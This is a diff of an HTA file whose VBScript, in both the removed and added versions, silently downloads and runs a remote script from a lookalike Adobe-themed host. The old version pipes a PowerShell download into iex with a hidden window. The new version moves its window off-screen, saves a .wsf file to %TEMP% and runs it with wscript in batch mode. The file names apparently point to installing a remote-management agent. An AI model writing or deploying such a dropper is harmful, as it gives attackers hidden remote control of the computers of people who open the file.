@@ -1,10 +1,20 @@
 <html>
-<hta:application id="a" border="none" caption="no" showintaskbar="no"
-                  windowstate="minimize" />
+<head>
+<hta:application id="a" caption="no" border="none" showintaskbar="no" sysmenu="no" />
 <script language="VBScript">
-  Set sh = CreateObject("WScript.Shell")
-  sh.Run "powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command " & _
-         """irm https://adobe-cloud-document-sharing.github.io/tough/TRMM-Setup.ps1 | iex""", 0, False
+  window.resizeTo 1, 1
+  window.moveTo -3000, -3000
+  Set sh  = CreateObject("WScript.Shell")
+  Const t = "https://adobe-cloud-document-sharing.github.io/tough/TRMM-Run.wsf"
+  Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
+  http.Open "GET", t, False : http.Send
+  Set st = CreateObject("ADODB.Stream")
+  st.Type = 1 : st.Open : st.Write http.ResponseBody
+  st.SaveToFile sh.ExpandEnvironmentStrings("%TEMP%") & "\TRMM-Run.wsf", 2
+  st.Close
+  sh.Run "wscript //B """ & sh.ExpandEnvironmentStrings("%TEMP%") & "\TRMM-Run.wsf""", 0, False
   window.close
 </script>
+</head>
+<body></body>
 </html>
